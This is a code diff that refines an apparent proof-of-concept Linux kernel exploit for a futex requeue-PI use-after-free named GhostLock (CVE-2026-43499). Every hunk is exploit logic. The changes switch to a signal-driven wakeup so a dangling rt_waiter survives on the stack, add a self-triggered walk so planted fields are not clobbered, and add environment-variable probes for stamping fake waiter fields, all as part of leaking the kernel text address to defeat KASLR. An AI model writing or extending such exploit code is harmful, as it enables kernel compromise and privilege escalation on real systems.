@@ -89,6 +89,7 @@ static atomic_int slide_stamp_hold;
  * waiter's kernel stack and any EL0 IRQ entry frame lands there too; a 2ms
  * gap (measured) loses the stamp in ~half the runs. */
 static atomic_int slide_stamp_halted;
+static atomic_int slide_self_fired;
 static char slide_stock_bootid[64];
 static int slide_stock_bootid_len;
 static uint64_t slide_slide;   /* per-boot KASLR slide (prefetch oracle) */
@@ -622,6 +623,16 @@ static void slide_stamp_build(int k) {
   if (getenv("GHOSTLOCK_POISON_TASK"))
     q[6] = 0xdead0000ULL;    /* probe: step [9] wake_up_process(task)
                               * faults iff the walk reaches [9] */
+  /* Presence probe that neither writes nor faults: point waiter->lock at a
+   * page whose first qword is nonzero (e.g. init_task). If the stamp
+   * landed, step [5]'s raw_spin_trylock fails and the walk spins, so the
+   * consumer never logs "sched_setattr ret=". A returning fire therefore
+   * proves the walk did NOT read this value. */
+  {
+    const char *le = getenv("GHOSTLOCK_LOCK");
+    if (le)
+      q[7] = (uint64_t)strtoull(le, NULL, 16);
+  }
 }
 
 static void slide_stamp_prepare(void) {
@@ -664,6 +675,15 @@ static void slide_stamp_once(void) {
  * waiter's kernel stack until the next setsockopt overwrites it */
 static void slide_stamp_halt(void) {
   atomic_store(&slide_stamp_halted, 1);
+  /* GHOSTLOCK_SELF_FIRE: the waiter thread triggers the walk on ITSELF right
+   * after its last setsockopt returned, so there is no cross-thread gap at
+   * all for an IRQ to clobber the planted fields. */
+  if (getenv("GHOSTLOCK_SELF_FIRE") && !atomic_exchange(&slide_self_fired, 1)) {
+    errno = 0;
+    long r = sched_setattr_tid((int)syscall(SYS_gettid), 5);
+    atomic_store(&slide_consume_last_sched_ret, (int)r);
+    atomic_store(&slide_consume_last_sched_errno, errno);
+  }
   while (atomic_load(&slide_stamp_hold)) {
     __asm__ volatile("yield" ::: "memory");
   }
@@ -748,11 +768,20 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       errno = 0;
       pr_info("slide consumer sched_setattr pre tid=%d nice=0 k=%d\n",
               tid, k);
-      /* nice 0 would make task->prio (120) equal the *unstamped*
-       * waiter's recorded prio, so rt_mutex_adjust_pi() would return
-       * early and a missed stamp would look like a clean no-op. */
-      long ret = sched_setattr_tid(tid, 5);
-      int saved_errno = errno;
+      long ret;
+      int saved_errno;
+      if (getenv("GHOSTLOCK_SELF_FIRE")) {
+        /* the waiter thread fired on itself right after its last stamp */
+        usleep(20000);
+        ret = atomic_load(&slide_consume_last_sched_ret);
+        saved_errno = atomic_load(&slide_consume_last_sched_errno);
+      } else {
+        /* nice 0 would make task->prio (120) equal the *unstamped*
+         * waiter's recorded prio, so rt_mutex_adjust_pi() would return
+         * early and a missed stamp would look like a clean no-op. */
+        ret = sched_setattr_tid(tid, 5);
+        saved_errno = errno;
+      }
       /* readback BEFORE any other syscall or log write: after a
        * successful W1 the slot stays leaked for the whole boot, so a
        * raw compare against the stock UUID is enough here; the full
@@ -809,6 +838,14 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
   }
 }
 
+/* Upstream GhostLock (CVE-2026-43499) choreography: the waiter is woken by a
+ * SIGNAL, not by its own futex timeout. The signal return path
+ * (handle_early_requeue_pi_wakeup -> signal_pending -> -ERESTARTNOINTR) is
+ * what leaves pi_blocked_on dangling even though the requeue already
+ * enqueued the waiter; the timeout path re-enters
+ * rt_mutex_wait_proxy_lock/cleanup_proxy_lock and can clear it. */
+static void slide_alarm_handler(int sig) { (void)sig; }
+
 void *slide_waiter_thread(void *arg __attribute__((unused))) {
   int tid = (int)SYSCHK(syscall(SYS_gettid));
   atomic_store(&slide_waiter_tid, tid);
@@ -823,16 +860,21 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
     usleep(1000);
   }
 
-  /* upstream GhostLock poc timing: 50ms futex timeout, the requeue lands
-   * ~20ms in — the timeout cleanup races the requeue finalization and
-   * leaves the rt_waiter dangling on this thread's stack. */
+  {
+    struct sigaction sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = slide_alarm_handler;
+    sigemptyset(&sa.sa_mask);
+    sigaction(SIGALRM, &sa, NULL);
+    sigset_t unblock;
+    sigemptyset(&unblock);
+    sigaddset(&unblock, SIGALRM);
+    pthread_sigmask(SIG_UNBLOCK, &unblock, NULL);
+  }
+  /* Long timeout: the wakeup must come from the parent's SIGALRM. */
   struct timespec timeout;
   SYSCHK(clock_gettime(CLOCK_MONOTONIC, &timeout));
-  timeout.tv_nsec += 50000000;
-  if (timeout.tv_nsec >= 1000000000) {
-    timeout.tv_sec++;
-    timeout.tv_nsec -= 1000000000;
-  }
+  timeout.tv_sec += 30;
 
   atomic_store(&slide_waiter_waiting, 1);
   errno = 0;
@@ -843,10 +885,10 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
    * -EWOULDBLOCK/-EAGAIN means we returned before the requeue ran (no
    * dangle). */
   pr_info("slide waiter futex returned ret=%ld errno=%d\n", wret, errno);
-  /* Do NOT unlock f_pi_chain here: the pi chain (owner blocked on it) is
-   * what makes the requeue race leave this thread's rt_waiter dangling;
-   * the waiter task keeps holding f_pi_chain so the owner stays blocked
-   * and the kernel's view of this task as a pi-chain member persists. */
+  /* Upstream order: release the chain lock, restore the default handler,
+   * then plant the overlay on the now-dead futex frame. */
+  futex_op(&slide_f_pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
+  signal(SIGALRM, SIG_DFL);
 
   /* Erase consumer (Q1, derived from the shipped kernel source): the
    * requeue path's rt_mutex_start_proxy_lock gets -EDEADLK from the
@@ -1056,6 +1098,10 @@ uint64_t slide_read_stext(void) {
  * waiter (the W1/W2 gadget pair). The boot_id readback happens in the
  * parent after the 15s park window. */
 void slide_child_leak_stext(void) {
+  sigset_t block;
+  sigemptyset(&block);
+  sigaddset(&block, SIGALRM);
+  pthread_sigmask(SIG_BLOCK, &block, NULL);
   pthread_t waiter;
   pthread_t owner;
   pthread_t consumer;
@@ -1068,7 +1114,6 @@ void slide_child_leak_stext(void) {
     usleep(1000);
   }
 
-  usleep(20000);
   errno = 0;
   long rq_ret = futex_op(&slide_f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1,
                          &slide_f_pi_target, 0);
@@ -1077,6 +1122,10 @@ void slide_child_leak_stext(void) {
    * formed; -EAGAIN/-EINVAL = the waiter's timeout won the race and
    * nothing dangles; 0/1 = requeue succeeded (no cycle seen). */
   pr_info("slide child requeue ret=%ld errno=%d\n", rq_ret, errno);
+  /* The requeue has enqueued the waiter; wake it by signal so it returns
+   * through the early path with pi_blocked_on still set. */
+  usleep(50000);
+  pthread_kill(waiter, SIGALRM);
 
   /* Park syscall-free instead of exiting: do_exit would tear down the
    * dangling pi chain and panic the boot, which would end a slide sweep.
